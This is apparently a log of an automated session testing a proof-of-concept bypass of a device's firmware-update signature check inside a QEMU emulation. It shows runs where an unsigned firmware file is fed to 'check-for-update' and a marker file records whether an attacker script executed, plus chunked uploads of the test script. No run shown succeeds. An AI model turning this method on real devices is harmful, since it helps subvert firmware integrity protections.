@@ -1,0 +1,666 @@
+### building initramfs + booting QEMU ... (16:58:25)
+### BOOT_DONE {"boot_outcome": "BootFail", "arch": "armel", "bus_mode": "cfm", "boot_s": 85.603, "qemu_boot_s": 24.292085447348654, "error_code": "E_BOOT_READINESS_FAILED", "readiness": {"ready": false, "tcp_listening": false, "http_status": null, "body_bytes": 0, "hollow": true, "reason": "no TCP listener on guest port 80"}}
+### FIFO ready
+### STEP '' rc=0 (6.42s)
+$ sh /var/tmp/guest_emu.sh A sk0-unsigned 0 unsigned-poc.bsfw
+=== CASE A: Secure-keys=sk0-unsigned archive=0
+--- insmod nandsim.ko
+[   32.519332] [nandsim] warning: read_byte: unexpected data output cycle, state is STATE_READY return 0x0
+[   32.519673] [nandsim] warning: read_byte: unexpected data output cycle, state is STATE_READY return 0x0
+[   32.519859] [nandsim] warning: read_byte: unexpected data output cycle, state is STATE_READY return 0x0
+[   32.520041] [nandsim] warning: read_byte: unexpected data output cycle, state is STATE_READY return 0x0
+[   32.520219] [nandsim] warning: read_byte: unexpected data output cycle, state is STATE_READY return 0x0
+[   32.520393] [nandsim] warning: read_byte: unexpected data output cycle, state is STATE_READY return 0x0
+[   32.520957] nand: device found, Manufacturer ID: 0x98, Chip ID: 0x39
+[   32.521104] nand: Toshiba NAND 128MiB 1,8V 8-bit
+[   32.521230] nand: 128 MiB, SLC, erase size: 16 KiB, page size: 512, OOB size: 16
+[   32.522974] flash size: 128 MiB
+[   32.523094] page size: 512 bytes
+[   32.523176] OOB area size: 16 bytes
+[   32.523257] sector size: 16 KiB
+[   32.523331] pages number: 262144
+[   32.523405] pages per sector: 32
+[   32.523479] bus width: 8
+[   32.523541] bits in sector size: 14
+[   32.523617] bits in page size: 9
+[   32.523698] bits in OOB size: 4
+[   32.523776] flash size with OOB: 135168 KiB
+[   32.523865] page address bytes: 4
+[   32.523947] sector address bytes: 3
+[   32.524027] options: 0x42
+[   32.526984] Scanning device for bad blocks
+[   32.610091] Creating 1 MTD partitions on "NAND 128MiB 1,8V 8-bit":
+[   32.610737] 0x000000000000-0x000008000000 : "NAND simulator partition 0"
+[   32.629533] [nandsim] warning: CONFIG_MTD_PARTITIONED_MASTER must be enabled to expose debugfs stuff
+ln: /var/tmp/fp/self/self: No such file or directory
+ln: /var/tmp/fp/thread-self/thread-self: No such file or directory
+cp: can't stat '/var/tmp/poc/0': No such file or directory
+--- emulated /proc/boardid:
+Family: impala
+ID: QEMUEMUL001
+BOLT-version: 7.0.16
+Bootloader-version: 8.2.75
+Secure-boot: 0
+Secure-keys: sk0-unsigned
+--- /proc/mtd:
+dev:    size   erasesize  name
+mtd0: 08000000 00004000 "NAND simulator partition 0"
+--- /dev/mtd0:
+crw-------    1 root     root       90,   0 Dec 28 08:59 /dev/mtd0
+--- update file:
+sha256sum: can't open '/var/tmp/case/*.bsfw': No such file or directory
+--- $ check-for-update --scan /var/tmp/case
+BOOTLOADER ENVIRONMENT CORRUPT. PLEASE RUN MANUFACTURING TEST
+SRB not valid. Please run manufacturing test.
+No appropriate upgrade files found.
+scan_rc=1
+--- /tmp/b07_13_pwned:
+(absent: attacker applyfw.sh NOT executed)
+--- /var/run/apply-firmware-update.sh:
+(absent)
+--- files left in scan dir:
+drwxr-xr-x    2 root     root            40 Dec 28 08:59 .
+drwxr-xr-x    7 root     root           180 Dec 28 08:59 ..
+=== END A
+
+### STEP '' rc=0 (0.17s)
+$ sed -i '/ln -sf $RP/d' /var/tmp/guest_emu.sh; grep -c '' /var/tmp/guest_emu.sh
+39
+
+### STEP '' rc=0 (4.65s)
+$ sh /var/tmp/guest_emu.sh A 0 unsigned-poc.bsfw
+# sh /var/tmp/guest_emu.sh A 0 unsigned-poc.bsfw
+=== CASE A: Secure-keys=0 archive=unsigned-poc.bsfw
+--- emulated /proc/boardid:
+Family: impala
+ID: QEMUEMUL001
+BOLT-version: 7.0.16
+Bootloader-version: 8.2.75
+Secure-boot: 0
+Secure-keys: 0
+--- /proc/mtd:
+dev:    size   erasesize  name
+mtd0: 08000000 00004000 "NAND simulator partition 0"
+--- /dev/mtd0:
+crw-------    1 root     root       90,   0 Dec 28 08:59 /dev/mtd0
+--- update file:
+-rw-r--r--    1 root     root           908 Dec 28 09:00 impala-8.2.76-update.bsfw
+7dbe0a56001ededd7d5813ea0b8dd8f2c76495673bfd93e5536a1d7a81397db2  /var/tmp/case/impala-8.2.76-update.bsfw
+--- $ check-for-update --scan /var/tmp/case
+BOOTLOADER ENVIRONMENT CORRUPT. PLEASE RUN MANUFACTURING TEST
+SRB not valid. Please run manufacturing test.
+Failed to retrieve customer keys: Failed to find NAND partition named 'flash0.devid'
+Minimum firmware version not found in device tree!
+
+Unexpected exception during update: Failed to find NAND partition named 'flash0.devid'
+scan_rc=3
+--- /tmp/b07_13_pwned:
+(absent: attacker applyfw.sh NOT executed)
+--- /var/run/apply-firmware-update.sh:
+(absent)
+--- files left in scan dir:
+drwxr-xr-x    2 root     root            60 Dec 28 09:00 .
+drwxr-xr-x    7 root     root           180 Dec 28 09:00 ..
+-rw-r--r--    1 root     root           908 Dec 28 09:00 impala-8.2.76-update.bsfw
+=== END A
+
+### STEP '' rc=-1 (120.02s)
+$ busybox 2>&1 | tr "," "
+HOST-ERROR TimeoutError: Guest command timed out: busybox 2>&1 | tr "," "
+
+# busybox 2>&1 | tr "," "
+> echo __RC_292990_35__=$?
+> 
+
+### STEP '' rc=0 (0.25s)
+$ " | grep -c . ; which base64 gunzip zcat gzip xxd od ; busybox 2>&1 | grep -o "base64\|gunzip\|xxd\|uudecode" | sort -u
+# busybox 2>&1 | tr "," "
+> echo __RC_292990_35__=$?
+> " | grep -c . ; which base64 gunzip zcat gzip xxd od ; busybox 2>&1 | grep -o 
+"base64\|gunzip\|xxd\|uudecode" | sort -u
+C_292990_36__=$?
+241
+/bin/gunzip
+/bin/zcat
+/bin/gzip
+/bin/xxd
+/bin/od
+gunzip
+xxd
+
+### STEP '' rc=0 (0.02s)
+$ : > /var/tmp/_var_tmp_guest_emu.sh.b64
+# : > /var/tmp/_var_tmp_guest_emu.sh.b64
+
+### STEP '' rc=0 (0.05s)
+$ echo H4sIAAAAAAAC/5VWa1PjNhT97l9xMW55zMp2oEDHIXRgE6YMLFCy3S/NNqPYcqyJLHskGzZb+t97JTuJs+1220xmYsn3dc49usruTjDjMtCZswtX4RnpHcO8 >> /var/tmp/_var_tmp_guest_emu.sh.b64
+# echo H4sIAAAAAAAC/5VWa1PjNhT97l9xMW55zMp2oEDHIXRgE6YMLFCy3S/NNqPYcqyJLHskGzZb+
+t97JTuJs+1220xmYsn3dc49usruTjDjMtCZswtX4RnpHcO8 >> /var/tmp/_var_tmp_guest_emu.s
+h.b64
+
+### STEP '' rc=0 (0.05s)
+$ echo ZroimicMWF4LWvFCQqL4M1MRqFpqoBpUUVTApbWqspUlS95ALfMi4SlnCVwpPs+qMZ9LE/1hDD/6R/7ZiXVONez/Mnr3K6S1EKCXumL5GxiyGacSTv2eH5KT >> /var/tmp/_var_tmp_guest_emu.sh.b64
+# echo ZroimicMWF4LWvFCQqL4M1MRqFpqoBpUUVTApbWqspUlS95ALfMi4SlnCVwpPs+qMZ9LE/1hD
+D/6R/7ZiXVONez/Mnr3K6S1EKCXumL5GxiyGacSTv2eH5KT >> /var/tmp/_var_tmp_guest_emu.s
+h.b64
+
+### STEP '' rc=0 (0.05s)
+$ echo kFCV5yUsmJJMHPjOLsapNZ2zCHQGwTNVQZWXga14iiX4uHsu6IyJCzjXLK4VIwu21BC+9nCnLGKMGGcIhaRcMElzdmGDjtryIaMqeaGKQUrjCks02D68w20N >> /var/tmp/_var_tmp_guest_emu.sh.b64
+# echo kFCV5yUsmJJMHPjOLsapNZ2zCHQGwTNVQZWXga14iiX4uHsu6IyJCzjXLK4VIwu21BC+9nCnL
+GKMGGcIhaRcMElzdmGDjtryIaMqeaGKQUrjCks02D68w20N >> /var/tmp/_var_tmp_guest_emu.s
+h.b64
+
+### STEP '' rc=0 (0.05s)
+$ echo sugAglmBluRm2DIDVCbG4v7yfngQYUSAIGHPQV4lIdjPOQGJRprnsF+kKY85FSu8DUBA4mrBDhrvUhWxcV9721AIyOITWKubCqqz0Mc8PHFh38CxzajLBMEo >> /var/tmp/_var_tmp_guest_emu.sh.b64
+# echo sugAglmBluRm2DIDVCbG4v7yfngQYUSAIGHPQV4lIdjPOQGJRprnsF+kKY85FSu8DUBA4mrBD
+hrvUhWxcV9721AIyOITWKubCqqz0Mc8PHFh38CxzajLBMEo >> /var/tmp/_var_tmp_guest_emu.s
+h.b64
+
+### STEP '' rc=0 (0.05s)
+$ echo EEWx0JAWqhvSFs4TG1KxOeJWYMjoQyHF0vqPO8wJLhkg0ZxpmLHqhTFpRWBIQ9zLKuNyDkxohnJoUoCuKHqaSIohSLNn2q2XOUZbQM6Vwpp85+7yanQ3cL2e >> /var/tmp/_var_tmp_guest_emu.sh.b64
+# echo EEWx0JAWqhvSFs4TG1KxOeJWYMjoQyHF0vqPO8wJLhkg0ZxpmLHqhTFpRWBIQ9zLKuNyDkxoh
+nJoUoCuKHqaSIohSLNn2q2XOUZbQM6Vwpp85+7yanQ3cL2e >> /var/tmp/_var_tmp_guest_emu.s
+h.b64
+
+### STEP '' rc=0 (0.05s)
+$ echo 24fxLT4c4cPl09ufbz6McHXsOtePg3WX07IPT521wvVws4ypZg6LswLcwWAAby/HI/BshqgLaOCNb6EVwcBrk7kOT+E32AHCNqryUVBTBJAs4WPfoJEOQJOA >> /var/tmp/_var_tmp_guest_emu.sh.b64
+# echo 24fxLT4c4cPl09ufbz6McHXsOtePg3WX07IPT521wvVws4ypZg6LswLcwWAAby/HI/BshqgLa
+OCNb6EVwcBrk7kOT+E32AHCNqryUVBTBJAs4WPfoJEOQJOA >> /var/tmp/_var_tmp_guest_emu.s
+h.b64
+
+### STEP '' rc=0 (0.05s)
+$ echo EGLEj/1a9dRfFC6+bjfXMRa4CjYmcHTxfQ9eXyFQxRTZM8dEBbNaJ0DIf/HFFPki4QpICd7TI3jXj2arqGWFEfAkJ20LzMujCytBaQ7YV3Jaz45fhH4YECUD >> /var/tmp/_var_tmp_guest_emu.sh.b64
+# echo EGLEj/1a9dRfFC6+bjfXMRa4CjYmcHTxfQ9eXyFQxRTZM8dEBbNaJ0DIf/HFFPki4QpICd7TI
+3jXj2arqGWFEfAkJ20LzMujCytBaQ7YV3Jaz45fhH4YECUD >> /var/tmp/_var_tmp_guest_emu.s
+h.b64
+
+### STEP '' rc=0 (0.05s)
+$ echo qeknLoPDPiQFyIH3R7q7exj82UemkCdMHXgSPprQQgLR4Hqp224bF8kwUlXUcfZPnDopd1QOJLUeRufmtxWno5nBA97+XLES9n432o/2bDn4eOCUissqhT3E >> /var/tmp/_var_tmp_guest_emu.sh.b64
+# echo qeknLoPDPiQFyIH3R7q7exj82UemkCdMHXgSPprQQgLR4Hqp224bF8kwUlXUcfZPnDopd1QOJ
+LUeRufmtxWno5nBA97+XLES9n432o/2bDn4eOCUissqhT3E >> /var/tmp/_var_tmp_guest_emu.s
+h.b64
+
+### STEP '' rc=0 (0.05s)
+$ echo F5njoflnhj9MoQiaZ3MYJtL6wXfafLePy0TugREcGJ3BxaqKdeRrmnOxjIDnJRV0Im+GEZh5hd+7MOxN5NXD3XuCfGocjxGc+aHfO8VdHG2ioAlTm3fN1JvI >> /var/tmp/_var_tmp_guest_emu.sh.b64
+# echo F5njoflnhj9MoQiaZ3MYJtL6wXfafLePy0TugREcGJ3BxaqKdeRrmnOxjIDnJRV0Im+GEZh5h
+d+7MOxN5NXD3XuCfGocjxGc+aHfO8VdHG2ioAlTm3fN1JvI >> /var/tmp/_var_tmp_guest_emu.s
+h.b64
+
+### STEP '' rc=0 (0.05s)
+$ echo VoUzNIkgXK+NKk2NTUXj21U1Ky5QmjsQ4xhEijdToa13LcwtDeDLVgf/TwPoF1m/VXcUtmfY72gOF3G56SdO1GB1iPBl0LBFLOJT0swhf6bTl7bX1mkWnk17 >> /var/tmp/_var_tmp_guest_emu.sh.b64
+# echo VoUzNIkgXK+NKk2NTUXj21U1Ky5QmjsQ4xhEijdToa13LcwtDeDLVgf/TwPoF1m/VXcUtmfY7
+2gOF3G56SdO1GB1iPBl0LBFLOJT0swhf6bTl7bX1mkWnk17 >> /var/tmp/_var_tmp_guest_emu.s
+h.b64
+
+### STEP '' rc=0 (0.06s)
+$ echo x9PyRbJW7jhQAlqWYoljWeVm/q588WLaHLnVJbM9ySIcGjGttjc7XmvOtg1NsztGq2FtjIQGIjZbHbOmKjsvN4aGFJ3Ro5NTXeeGhcMG8sZt4kGcsXhB8GC1 >> /var/tmp/_var_tmp_guest_emu.sh.b64
+# echo x9PyRbJW7jhQAlqWYoljWeVm/q588WLaHLnVJbM9ySIcGjGttjc7XmvOtg1NsztGq2FtjIQGI
+jZbHbOmKjsvN4aGFJ3Ro5NTXeeGhcMG8sZt4kGcsXhB8GC1 >> /var/tmp/_var_tmp_guest_emu.s
+h.b64
+
+### STEP '' rc=0 (0.05s)
+$ echo yJB4HePo94au8/V3/XbgmOVUxQPvJ9fRguGZ+KFb/JesrpH+je4v9NDE2KczzSSKklYVjRfmNjPNSF/MfXr/8B7YJ5QqEn/gdrN+q3MdKr9l+q91bWU11OOt >> /var/tmp/_var_tmp_guest_emu.sh.b64
+# echo yJB4HePo94au8/V3/XbgmOVUxQPvJ9fRguGZ+KFb/JesrpH+je4v9NDE2KczzSSKklYVjRfmN
+jPNSF/MfXr/8B7YJ5QqEn/gdrN+q3MdKr9l+q91bWU11OOt >> /var/tmp/_var_tmp_guest_emu.s
+h.b64
+
+### STEP '' rc=0 (0.03s)
+$ echo xFLz9wMsTajNdSqKpHVugdH9sL0EXOcv4qJW0+sIAAA= >> /var/tmp/_var_tmp_guest_emu.sh.b64
+# echo xFLz9wMsTajNdSqKpHVugdH9sL0EXOcv4qJW0+sIAAA= >> /var/tmp/_var_tmp_guest_e
+mu.sh.b64
+
+### STEP '' rc=0 (0.07s)
+$ base64 -d /var/tmp/_var_tmp_guest_emu.sh.b64 | gunzip > /var/tmp/guest_emu.sh; echo push_rc=$?; wc -c /var/tmp/guest_emu.sh
+# base64 -d /var/tmp/_var_tmp_guest_emu.sh.b64 | gunzip > /var/tmp/guest_emu.sh;
+ echo push_rc=$?; wc -c /var/tmp/guest_emu.sh
+/bin/sh: base64: not found
+gunzip: invalid magic
+push_rc=1
+0 /var/tmp/guest_emu.sh
+
+### STEP '' rc=0 (0.02s)
+$ : > /var/tmp/push.gz
+# : > /var/tmp/push.gz
+
+### STEP '' rc=0 (0.12s)
+$ printf '\037\213\010\000\000\000\000\000\002\377\225\126\153\123\343\066\024\375\356\137\161\061\156\171\314\312\166\240' >> /var/tmp/push.gz
+# printf '\037\213\010\000\000\000\000\000\002\377\225\126\153\123\343\066\024\3
+75\356\137\161\061\156\171\314\312\166\240' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.1s)
+$ printf '\100\307\041\164\140\023\246\014\054\120\262\335\057\315\066\243\330\162\254\211\054\173\044\033\066\133\372\337' >> /var/tmp/push.gz
+# printf '\100\307\041\164\140\023\246\014\054\120\262\335\057\315\066\243\330\1
+62\254\211\054\173\044\033\066\133\372\337' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.07s)
+$ printf '\173\045\073\211\263\355\166\333\114\146\142\311\367\165\316\075\272\312\356\116\060\343\062\320\231\263\013\127' >> /var/tmp/push.gz
+# printf '\173\045\073\211\263\355\166\333\114\146\142\311\367\165\316\075\272\3
+12\356\116\060\343\062\320\231\263\013\127' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.11s)
+$ printf '\341\031\351\035\303\274\146\272\042\232\047\014\130\136\013\132\361\102\102\242\370\063\123\021\250\132\152\240' >> /var/tmp/push.gz
+# printf '\341\031\351\035\303\274\146\272\042\232\047\014\130\136\013\132\361\1
+02\102\242\370\063\123\021\250\132\152\240' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.12s)
+$ printf '\032\124\121\124\300\245\265\252\262\225\045\113\336\100\055\363\042\341\051\147\011\134\051\076\317\252\061\237' >> /var/tmp/push.gz
+# printf '\032\124\121\124\300\245\265\252\262\225\045\113\336\100\055\363\042\3
+41\051\147\011\134\051\076\317\252\061\237' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\113\023\375\141\014\077\372\107\376\331\211\165\116\065\354\377\062\172\367\053\244\265\020\240\227\272\142\371' >> /var/tmp/push.gz
+# printf '\113\023\375\141\014\077\372\107\376\331\211\165\116\065\354\377\062\1
+72\367\053\244\265\020\240\227\272\142\371' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\033\030\262\031\247\022\116\375\236\037\222\223\220\120\225\347\045\054\230\222\114\034\370\316\056\306\251\065' >> /var/tmp/push.gz
+# printf '\033\030\262\031\247\022\116\375\236\037\222\223\220\120\225\347\045\0
+54\230\222\114\034\370\316\056\306\251\065' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\235\263\010\164\006\301\063\125\101\225\227\201\255\170\212\045\370\270\173\056\350\214\211\013\070\327\054\256' >> /var/tmp/push.gz
+# printf '\235\263\010\164\006\301\063\125\101\225\227\201\255\170\212\045\370\2
+70\173\056\350\214\211\013\070\327\054\256' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\025\043\013\266\324\020\276\366\160\247\054\142\214\030\147\010\205\244\134\060\111\163\166\141\203\216\332\362' >> /var/tmp/push.gz
+# printf '\025\043\013\266\324\020\276\366\160\247\054\142\214\030\147\010\205\2
+44\134\060\111\163\166\141\203\216\332\362' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\041\243\052\171\241\212\101\112\343\012\113\064\330\076\274\303\155\015\262\350\000\202\131\201\226\344\146\330' >> /var/tmp/push.gz
+# printf '\041\243\052\171\241\212\101\112\343\012\113\064\330\076\274\303\155\0
+15\262\350\000\202\131\201\226\344\146\330' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\062\003\124\046\306\342\376\362\176\170\020\141\104\200\040\141\317\101\136\045\041\330\317\071\001\211\106\232' >> /var/tmp/push.gz
+# printf '\062\003\124\046\306\342\376\362\176\170\020\141\104\200\040\141\317\1
+01\136\045\041\330\317\071\001\211\106\232' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\347\260\137\244\051\217\071\025\053\274\015\100\100\342\152\301\016\032\357\122\025\261\161\137\173\333\120\010' >> /var/tmp/push.gz
+# printf '\347\260\137\244\051\217\071\025\053\274\015\100\100\342\152\301\016\0
+32\357\122\025\261\161\137\173\333\120\010' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.12s)
+$ printf '\310\342\023\130\253\233\012\252\263\320\307\074\074\161\141\337\300\261\315\250\313\004\301\050\020\105\261\320' >> /var/tmp/push.gz
+# printf '\310\342\023\130\253\233\012\252\263\320\307\074\074\161\141\337\300\2
+61\315\250\313\004\301\050\020\105\261\320' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.12s)
+$ printf '\220\026\252\033\322\026\316\023\033\122\261\071\342\126\140\310\350\103\041\305\322\372\217\073\314\011\056\031' >> /var/tmp/push.gz
+# printf '\220\026\252\033\322\026\316\023\033\122\261\071\342\126\140\310\350\1
+03\041\305\322\372\217\073\314\011\056\031' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.07s)
+$ printf '\040\321\234\151\230\261\352\205\061\151\105\140\110\103\334\313\052\343\162\016\114\150\206\162\150\122\200\256' >> /var/tmp/push.gz
+# printf '\040\321\234\151\230\261\352\205\061\151\105\140\110\103\334\313\052\3
+43\162\016\114\150\206\162\150\122\200\256' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.11s)
+$ printf '\050\172\232\110\212\041\110\263\147\332\255\227\071\106\133\100\316\225\302\232\174\347\356\362\152\164\067\160' >> /var/tmp/push.gz
+# printf '\050\172\232\110\212\041\110\263\147\332\255\227\071\106\133\100\316\2
+25\302\232\174\347\356\362\152\164\067\160' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\275\236\333\207\361\055\076\034\341\303\345\323\333\237\157\076\214\160\165\354\072\327\217\203\165\227\323\262' >> /var/tmp/push.gz
+# printf '\275\236\333\207\361\055\076\034\341\303\345\323\333\237\157\076\214\1
+60\165\354\072\327\217\203\165\227\323\262' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.12s)
+$ printf '\017\117\235\265\302\365\160\263\214\251\146\016\213\263\002\334\301\140\000\157\057\307\043\360\154\206\250\013' >> /var/tmp/push.gz
+# printf '\017\117\235\265\302\365\160\263\214\251\146\016\213\263\002\334\301\1
+40\000\157\057\307\043\360\154\206\250\013' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\150\340\215\157\241\025\301\300\153\223\271\016\117\341\067\330\001\302\066\252\362\121\120\123\004\220\054\341' >> /var/tmp/push.gz
+# printf '\150\340\215\157\241\025\301\300\153\223\271\016\117\341\067\330\001\3
+02\066\252\362\121\120\123\004\220\054\341' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.1s)
+$ printf '\143\337\240\221\016\100\223\200\020\142\304\217\375\132\365\324\137\024\056\276\156\067\327\061\026\270\012\066' >> /var/tmp/push.gz
+# printf '\143\337\240\221\016\100\223\200\020\142\304\217\375\132\365\324\137\0
+24\056\276\156\067\327\061\026\270\012\066' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.11s)
+$ printf '\046\160\164\361\175\017\136\137\041\120\305\024\331\063\307\104\005\263\132\047\100\310\177\361\305\024\371\042' >> /var/tmp/push.gz
+# printf '\046\160\164\361\175\017\136\137\041\120\305\024\331\063\307\104\005\2
+63\132\047\100\310\177\361\305\024\371\042' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.08s)
+$ printf '\341\012\110\011\336\323\043\170\327\217\146\253\250\145\205\021\360\044\047\155\013\314\313\243\013\053\101\151' >> /var/tmp/push.gz
+# printf '\341\012\110\011\336\323\043\170\327\217\146\253\250\145\205\021\360\0
+44\047\155\013\314\313\243\013\053\101\151' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\016\330\127\162\132\317\216\137\204\176\030\020\045\003\251\351\047\056\203\303\076\044\005\310\201\367\107\272' >> /var/tmp/push.gz
+# printf '\016\330\127\162\132\317\216\137\204\176\030\020\045\003\251\351\047\0
+56\203\303\076\044\005\310\201\367\107\272' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\273\173\030\374\331\107\246\220\047\114\035\170\022\076\232\320\102\002\321\340\172\251\333\156\033\027\311\060' >> /var/tmp/push.gz
+# printf '\273\173\030\374\331\107\246\220\047\114\035\170\022\076\232\320\102\0
+02\321\340\172\251\333\156\033\027\311\060' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\122\125\324\161\366\117\234\072\051\167\124\016\044\265\036\106\347\346\267\025\247\243\231\301\003\336\376\134' >> /var/tmp/push.gz
+# printf '\122\125\324\161\366\117\234\072\051\167\124\016\044\265\036\106\347\3
+46\267\025\247\243\231\301\003\336\376\134' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\261\022\366\176\067\332\217\366\154\071\370\170\340\224\212\313\052\205\075\304\027\231\343\241\371\147\206\077' >> /var/tmp/push.gz
+# printf '\261\022\366\176\067\332\217\366\154\071\370\170\340\224\212\313\052\2
+05\075\304\027\231\343\241\371\147\206\077' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\114\241\010\232\147\163\030\046\322\372\301\167\332\174\267\217\313\104\356\201\021\034\030\235\301\305\252\212' >> /var/tmp/push.gz
+# printf '\114\241\010\232\147\163\030\046\322\372\301\167\332\174\267\217\313\1
+04\356\201\021\034\030\235\301\305\252\212' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.11s)
+$ printf '\165\344\153\232\163\261\214\200\347\045\025\164\042\157\206\021\230\171\205\337\273\060\354\115\344\325\303\335' >> /var/tmp/push.gz
+# printf '\165\344\153\232\163\261\214\200\347\045\025\164\042\157\206\021\230\1
+71\205\337\273\060\354\115\344\325\303\335' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\173\202\174\152\034\217\021\234\371\241\337\073\305\135\034\155\242\240\011\123\233\167\315\324\233\310\126\205' >> /var/tmp/push.gz
+# printf '\173\202\174\152\034\217\021\234\371\241\337\073\305\135\034\155\242\2
+40\011\123\233\167\315\324\233\310\126\205' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\063\064\211\040\134\257\215\052\115\215\115\105\343\333\125\065\053\056\120\232\073\020\343\030\104\212\067\123' >> /var/tmp/push.gz
+# printf '\063\064\211\040\134\257\215\052\115\215\115\105\343\333\125\065\053\0
+56\120\232\073\020\343\030\104\212\067\123' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\241\255\167\055\314\055\015\340\313\126\007\377\117\003\350\027\131\277\125\167\024\266\147\330\357\150\016\027' >> /var/tmp/push.gz
+# printf '\241\255\167\055\314\055\015\340\313\126\007\377\117\003\350\027\131\2
+77\125\167\024\266\147\330\357\150\016\027' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\161\271\351\047\116\324\140\165\210\360\145\320\260\105\054\342\123\322\314\041\177\246\323\227\266\327\326\151' >> /var/tmp/push.gz
+# printf '\161\271\351\047\116\324\140\165\210\360\145\320\260\105\054\342\123\3
+22\314\041\177\246\323\227\266\327\326\151' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\026\236\115\173\307\323\362\105\262\126\356\070\120\002\132\226\142\211\143\131\345\146\376\256\174\361\142\332' >> /var/tmp/push.gz
+# printf '\026\236\115\173\307\323\362\105\262\126\356\070\120\002\132\226\142\2
+11\143\131\345\146\376\256\174\361\142\332' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\034\271\325\045\263\075\311\042\034\032\061\255\266\067\073\136\153\316\266\015\115\263\073\106\253\141\155\214' >> /var/tmp/push.gz
+# printf '\034\271\325\045\263\075\311\042\034\032\061\255\266\067\073\136\153\3
+16\266\015\115\263\073\106\253\141\155\214' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\204\006\042\066\133\035\263\246\052\073\057\067\206\206\024\235\321\243\223\123\135\347\206\205\303\006\362\306' >> /var/tmp/push.gz
+# printf '\204\006\042\066\133\035\263\246\052\073\057\067\206\206\024\235\321\2
+43\223\123\135\347\206\205\303\006\362\306' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\155\342\101\234\261\170\101\360\140\265\310\220\170\035\343\350\367\206\256\363\365\167\375\166\340\230\345\124' >> /var/tmp/push.gz
+# printf '\155\342\101\234\261\170\101\360\140\265\310\220\170\035\343\350\367\2
+06\256\363\365\167\375\166\340\230\345\124' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\305\003\357\047\327\321\202\341\231\370\241\133\374\227\254\256\221\376\215\356\057\364\320\304\330\247\063\315' >> /var/tmp/push.gz
+# printf '\305\003\357\047\327\321\202\341\231\370\241\133\374\227\254\256\221\3
+76\215\356\057\364\320\304\330\247\063\315' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\044\212\222\126\025\215\027\346\066\063\315\110\137\314\175\172\377\360\036\330\047\224\052\022\177\340\166\263' >> /var/tmp/push.gz
+# printf '\044\212\222\126\025\215\027\346\066\063\315\110\137\314\175\172\377\3
+60\036\330\047\224\052\022\177\340\166\263' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\176\253\163\035\052\277\145\372\257\165\155\145\065\324\343\255\304\122\363\367\003\054\115\250\315\165\052\212' >> /var/tmp/push.gz
+# printf '\176\253\163\035\052\277\145\372\257\165\155\145\065\324\343\255\304\1
+22\363\367\003\054\115\250\315\165\052\212' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.05s)
+$ printf '\244\165\156\201\321\375\260\275\004\134\347\057\342\242\126\323\353\010\000\000' >> /var/tmp/push.gz
+# printf '\244\165\156\201\321\375\260\275\004\134\347\057\342\242\126\323\353\0
+10\000\000' >> /var/tmp/push.gz
+
+### STEP '' rc=0 (0.14s)
+$ gunzip -c /var/tmp/push.gz > /var/tmp/guest_emu.sh; echo push_rc=$?; wc -c /var/tmp/guest_emu.sh
+# gunzip -c /var/tmp/push.gz > /var/tmp/guest_emu.sh; echo push_rc=$?; wc -c /va
+r/tmp/guest_emu.sh
+push_rc=0
+2283 /var/tmp/guest_emu.sh
+
+### STEP '' rc=0 (4.69s)
+$ sh /var/tmp/guest_emu.sh A 0 unsigned-poc.bsfw
+# sh /var/tmp/guest_emu.sh A 0 unsigned-poc.bsfw
+94__=$?
+=== CASE A: Secure-keys=0 archive=unsigned-poc.bsfw
+--- emulated /proc/boardid:
+Family: impala
+ID: QEMUEMUL001
+BOLT-version: 7.0.16
+Bootloader-version: 8.2.75
+Secure-boot: 0
+Secure-keys: 0
+--- /proc/mtd:
+dev:    size   erasesize  name
+mtd0: 08000000 00004000 "flash0.devid"
+--- /dev/mtd0:
+crw-------    1 root     root       90,   0 Dec 28 08:59 /dev/mtd0
+--- update file:
+-rw-r--r--    1 root     root           908 Dec 28 09:03 impala-8.2.76-update.bsfw
